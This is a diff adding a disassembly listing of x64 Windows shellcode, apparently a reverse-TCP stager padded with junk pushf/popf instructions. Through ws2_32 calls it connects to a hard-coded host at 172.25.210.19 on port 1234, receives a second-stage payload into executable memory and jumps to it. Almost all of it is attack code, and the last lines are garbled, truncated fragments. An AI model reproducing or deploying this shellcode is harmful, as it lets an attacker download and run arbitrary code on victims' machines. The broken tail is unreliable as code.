@@ -1,0 +1,189 @@
+0x0 bytearray(b'\xfc') 1  cld  
+0x1 bytearray(b'H\x83\xe4\xf0') 4  and  rsp, 0xfffffffffffffff0
+0x5 bytearray(b'\xe8\xf1\x00\x00\x00') 5  call  0xfb
+0xa bytearray(b'AQ') 2  push  r9
+0xc bytearray(b'AP') 2  push  r8
+0xe bytearray(b'R') 1  push  rdx
+0xf bytearray(b'Q') 1  push  rcx
+0x10 bytearray(b'V') 1  push  rsi
+0x11 bytearray(b'H\xc7\xc2\x00\x00\x00\x00') 7  mov  rdx, 0
+0x18 bytearray(b'eH\x8bR`') 5  mov  rdx, qword ptr gs:[rdx + 0x60]
+0x1d bytearray(b'H\x8bR\x18') 4  mov  rdx, qword ptr [rdx + 0x18]
+0x21 bytearray(b'H\x8bR ') 4  mov  rdx, qword ptr [rdx + 0x20]
+0x25 bytearray(b'I\xc7\xc1\x00\x00\x00\x00') 7  mov  r9, 0
+0x2c bytearray(b'H\x8brP') 4  mov  rsi, qword ptr [rdx + 0x50]
+0x30 bytearray(b'H\x0f\xb7JJ') 5  movzx  rcx, word ptr [rdx + 0x4a]
+0x35 bytearray(b'f\x9c') 2  pushf  
+0x37 bytearray(b'f\x9d') 2  popf  
+0x39 bytearray(b'H\xc7\xc0\x00\x00\x00\x00') 7  mov  rax, 0
+0x40 bytearray(b'\xac') 1  lodsb  al, byte ptr [rsi]
+0x41 bytearray(b'<a') 2  cmp  al, 0x61
+0x43 bytearray(b'|\x02') 2  jl  0x47
+0x45 bytearray(b', ') 2  sub  al, 0x20
+0x47 bytearray(b'A\xc1\xc9\r') 4  ror  r9d, 0xd
+0x4b bytearray(b'A\x01\xc1') 3  add  r9d, eax
+0x4e bytearray(b'f\x9c') 2  pushf  
+0x50 bytearray(b'H\xff\xc9') 3  dec  rcx
+0x53 bytearray(b'u\xe2') 2  jne  0x37
+0x55 bytearray(b'f\x9d') 2  popf  
+0x57 bytearray(b'R') 1  push  rdx
+0x58 bytearray(b'H\x8bR ') 4  mov  rdx, qword ptr [rdx + 0x20]
+0x5c bytearray(b'\x8bB<') 3  mov  eax, dword ptr [rdx + 0x3c]
+0x5f bytearray(b'H\x01\xd0') 3  add  rax, rdx
+0x62 bytearray(b'AQ') 2  push  r9
+0x64 bytearray(b'f\x81x\x18\x0b\x02') 6  cmp  word ptr [rax + 0x18], 0x20b
+0x6a bytearray(b'\x0f\x85\x80\x00\x00\x00') 6  jne  0xf0
+0x70 bytearray(b'\x8b\x80\x88\x00\x00\x00') 6  mov  eax, dword ptr [rax + 0x88]
+0x76 bytearray(b'H\x85\xc0') 3  test  rax, rax
+0x79 bytearray(b'tu') 2  je  0xf0
+0x7b bytearray(b'H\x01\xd0') 3  add  rax, rdx
+0x7e bytearray(b'\x8bH\x18') 3  mov  ecx, dword ptr [rax + 0x18]
+0x81 bytearray(b'P') 1  push  rax
+0x82 bytearray(b'D\x8b@ ') 4  mov  r8d, dword ptr [rax + 0x20]
+0x86 bytearray(b'I\x01\xd0') 3  add  r8, rdx
+0x89 bytearray(b'f\x9c') 2  pushf  
+0x8b bytearray(b'H\x83\xf9\x00') 4  cmp  rcx, 0
+0x8f bytearray(b't\\') 2  je  0xed
+0x91 bytearray(b'f\x9d') 2  popf  
+0x93 bytearray(b'M1\xc9') 3  xor  r9, r9
+0x96 bytearray(b'H\xff\xc9') 3  dec  rcx
+0x99 bytearray(b'A\x8b4\x88') 4  mov  esi, dword ptr [r8 + rcx*4]
+0x9d bytearray(b'H\x01\xd6') 3  add  rsi, rdx
+0xa0 bytearray(b'H1\xc0') 3  xor  rax, rax
+0xa3 bytearray(b'\xac') 1  lodsb  al, byte ptr [rsi]
+0xa4 bytearray(b'A\xc1\xc9\r') 4  ror  r9d, 0xd
+0xa8 bytearray(b'A\x01\xc1') 3  add  r9d, eax
+0xab bytearray(b'8\xe0') 2  cmp  al, ah
+0xad bytearray(b'u\xf1') 2  jne  0xa0
+0xaf bytearray(b'L\x03L$\x08') 5  add  r9, qword ptr [rsp + 8]
+0xb4 bytearray(b'E9\xd1') 3  cmp  r9d, r10d
+0xb7 bytearray(b'u\xd0') 2  jne  0x89
+0xb9 bytearray(b'X') 1  pop  rax
+0xba bytearray(b'D\x8b@$') 4  mov  r8d, dword ptr [rax + 0x24]
+0xbe bytearray(b'I\x01\xd0') 3  add  r8, rdx
+0xc1 bytearray(b'fA\x8b\x0cH') 5  mov  cx, word ptr [r8 + rcx*2]
+0xc6 bytearray(b'D\x8b@\x1c') 4  mov  r8d, dword ptr [rax + 0x1c]
+0xca bytearray(b'I\x01\xd0') 3  add  r8, rdx
+0xcd bytearray(b'A\x8b\x04\x88') 4  mov  eax, dword ptr [r8 + rcx*4]
+0xd1 bytearray(b'H\x01\xd0') 3  add  rax, rdx
+0xd4 bytearray(b'AX') 2  pop  r8
+0xd6 bytearray(b'AX') 2  pop  r8
+0xd8 bytearray(b'^') 1  pop  rsi
+0xd9 bytearray(b'Y') 1  pop  rcx
+0xda bytearray(b'Z') 1  pop  rdx
+0xdb bytearray(b'AX') 2  pop  r8
+0xdd bytearray(b'AY') 2  pop  r9
+0xdf bytearray(b'AZ') 2  pop  r10
+0xe1 bytearray(b'H\x83\xec ') 4  sub  rsp, 0x20
+0xe5 bytearray(b'AR') 2  push  r10
+0xe7 bytearray(b'\xff\xe0') 2  jmp  rax
+0xe9 bytearray(b'\xeb\x02') 2  jmp  0xed
+0xeb bytearray(b'f\x9c') 2  pushf  
+0xed bytearray(b'f\x9d') 2  popf  
+0xef bytearray(b'X') 1  pop  rax
+0xf0 bytearray(b'AY') 2  pop  r9
+0xf2 bytearray(b'Z') 1  pop  rdx
+0xf3 bytearray(b'H\x8b\x12') 3  mov  rdx, qword ptr [rdx]
+0xf6 bytearray(b'\xe9*\xff\xff\xff') 5  jmp  0x25
+0xfb bytearray(b']') 1  pop  rbp
+0xfc bytearray(b'I\xbews2_32\x00\x00') 10  movabs  r14, 0x32335f327377
+0x106 bytearray(b'AV') 2  push  r14
+0x108 bytearray(b'I\x89\xe6') 3  mov  r14, rsp
+0x10b bytearray(b'H\x81\xec\xa0\x01\x00\x00') 7  sub  rsp, 0x1a0
+0x112 bytearray(b'I\x89\xe5') 3  mov  r13, rsp
+0x115 bytearray(b'I\xbc\x02\x00\x04\xd2\xac\x19\xd2\x13') 10  movabs  r12, 0x13d219acd2040002
+0x11f bytearray(b'AT') 2  push  r12
+0x121 bytearray(b'I\x89\xe4') 3  mov  r12, rsp
+0x124 bytearray(b'L\x89\xf1') 3  mov  rcx, r14
+0x127 bytearray(b'A\xbaLw&\x07') 6  mov  r10d, 0x726774c
+0x12d bytearray(b'\xff\xd5') 2  call  rbp
+0x12f bytearray(b'L\x89\xea') 3  mov  rdx, r13
+0x132 bytearray(b'h\x01\x01\x00\x00') 5  push  0x101
+0x137 bytearray(b'Y') 1  pop  rcx
+0x138 bytearray(b'A\xba)\x80k\x00') 6  mov  r10d, 0x6b8029
+0x13e bytearray(b'\xff\xd5') 2  call  rbp
+0x140 bytearray(b'j\n') 2  push  0xa
+0x142 bytearray(b'A^') 2  pop  r14
+0x144 bytearray(b'P') 1  push  rax
+0x145 bytearray(b'P') 1  push  rax
+0x146 bytearray(b'M1\xc9') 3  xor  r9, r9
+0x149 bytearray(b'M1\xc0') 3  xor  r8, r8
+0x14c bytearray(b'H\xff\xc0') 3  inc  rax
+0x14f bytearray(b'H\x89\xc2') 3  mov  rdx, rax
+0x152 bytearray(b'H\xff\xc0') 3  inc  rax
+0x155 bytearray(b'H\x89\xc1') 3  mov  rcx, rax
+0x158 bytearray(b'A\xba\xea\x0f\xdf\xe0') 6  mov  r10d, 0xe0df0fea
+0x15e bytearray(b'\xff\xd5') 2  call  rbp
+0x160 bytearray(b'H\x89\xc7') 3  mov  rdi, rax
+0x163 bytearray(b'j\x10') 2  push  0x10
+0x165 bytearray(b'AX') 2  pop  r8
+0x167 bytearray(b'L\x89\xe2') 3  mov  rdx, r12
+0x16a bytearray(b'H\x89\xf9') 3  mov  rcx, rdi
+0x16d bytearray(b'A\xba\x99\xa5ta') 6  mov  r10d, 0x6174a599
+0x173 bytearray(b'\xff\xd5') 2  call  rbp
+0x175 bytearray(b'\x85\xc0') 2  test  eax, eax
+0x177 bytearray(b't\n') 2  je  0x183
+0x179 bytearray(b'I\xff\xce') 3  dec  r14
+0x17c bytearray(b'u\xe5') 2  jne  0x163
+0x17e bytearray(b'\xe8\x93\x00\x00\x00') 5  call  0x216
+0x183 bytearray(b'H\x83\xec\x10') 4  sub  rsp, 0x10
+0x187 bytearray(b'H\x89\xe2') 3  mov  rdx, rsp
+0x18a bytearray(b'M1\xc9') 3  xor  r9, r9
+0x18d bytearray(b'j\x04') 2  push  4
+0x18f bytearray(b'AX') 2  pop  r8
+0x191 bytearray(b'H\x89\xf9') 3  mov  rcx, rdi
+0x194 bytearray(b'A\xba\x02\xd9\xc8_') 6  mov  r10d, 0x5fc8d902
+0x19a bytearray(b'\xff\xd5') 2  call  rbp
+0x19c bytearray(b'\x83\xf8\x00') 3  cmp  eax, 0
+0x19f bytearray(b'~U') 2  jle  0x1f6
+0x1a1 bytearray(b'H\x83\xc4 ') 4  add  rsp, 0x20
+0x1a5 bytearray(b'^') 1  pop  rsi
+0x1a6 bytearray(b'\x89\xf6') 2  mov  esi, esi
+0x1a8 bytearray(b'j@') 2  push  0x40
+0x1aa bytearray(b'AY') 2  pop  r9
+0x1ac bytearray(b'h\x00\x10\x00\x00') 5  push  0x1000
+0x1b1 bytearray(b'AX') 2  pop  r8
+0x1b3 bytearray(b'H\x89\xf2') 3  mov  rdx, rsi
+0x1b6 bytearray(b'H1\xc9') 3  xor  rcx, rcx
+0x1b9 bytearray(b'A\xbaX\xa4S\xe5') 6  mov  r10d, 0xe553a458
+0x1bf bytearray(b'\xff\xd5') 2  call  rbp
+0x1c1 bytearray(b'H\x89\xc3') 3  mov  rbx, rax
+0x1c4 bytearray(b'I\x89\xc7') 3  mov  r15, rax
+0x1c7 bytearray(b'M1\xc9') 3  xor  r9, r9
+0x1ca bytearray(b'I\x89\xf0') 3  mov  r8, rsi
+0x1cd bytearray(b'H\x89\xda') 3  mov  rdx, rbx
+0x1d0 bytearray(b'H\x89\xf9') 3  mov  rcx, rdi
+0x1d3 bytearray(b'A\xba\x02\xd9\xc8_') 6  mov  r10d, 0x5fc8d902
+0x1d9 bytearray(b'\xff\xd5') 2  call  rbp
+0x1db bytearray(b'\x83\xf8\x00') 3  cmp  eax, 0
+0x1de bytearray(b'}(') 2  jge  0x208
+0x1e0 bytearray(b'X') 1  pop  rax
+0x1e1 bytearray(b'AW') 2  push  r15
+0x1e3 bytearray(b'Y') 1  pop  rcx
+0x1e4 bytearray(b'h\x00@\x00\x00') 5  push  0x4000
+0x1e9 bytearray(b'AX') 2  pop  r8
+0x1eb bytearray(b'j\x00') 2  push  0
+0x1ed bytearray(b'Z') 1  pop  rdx
+0x1ee bytearray(b'A\xba\x0b/\x0f0') 6  mov  r10d, 0x300f2f0b
+0x1f4 bytearray(b'\xff\xd5') 2  call  rbp
+0x1f6 bytearray(b'W') 1  push  rdi
+0x1f7 bytearray(b'Y') 1  pop  rcx
+0x1f8 bytearray(b'A\xbaunMa') 6  mov  r10d, 0x614d6e75
+0x1fe bytearray(b'\xff\xd5') 2  call  rbp
+0x200 bytearray(b'I\xff\xce') 3  dec  r14
+0x203 bytearray(b'\xe9<\xff\xff\xff') 5  jmp  0x144
+0x208 bytearray(b'H\x01\xc3') 3  add  rbx, rax
+0x20b bytearray(b'H)\xc6') 3  sub  rsi, rax
+0x20e bytearray(b'H\x85\xf6') 3  test  rsi, rsi
+0x211 bytearray(b'u\xb4') 2  jne  0x1c7
+0x213 bytearray(b'A\xff\xe7') 3  jmp  r15
+0x216 bytearray(b'X') 1  pop  rax
+0x217 bytearray(b'j\x00') 2  push  0
+0x219 bytearray(b'Y') 1  pop  rcx
+0x21a bytearray(b'I\xc7\xc2\xf0\xb5\xa2V') 7  mov  r10, 0x56a2b5f0
+0x221 bytearray(b'\xff\xd5') 2  call  rbp
+l  rbp
+earray(b'Y') 1  pop  rcx
+0x237 bytearray(b'I\xc7\xc2\xf0\xb5\xa2V') 7  mov  r10, 0x56a2b5f0
+0x23e bytearray(b'\xff\xd5') 2  call  rbp
+array(b'\xff\xd5') 2  call  rbp
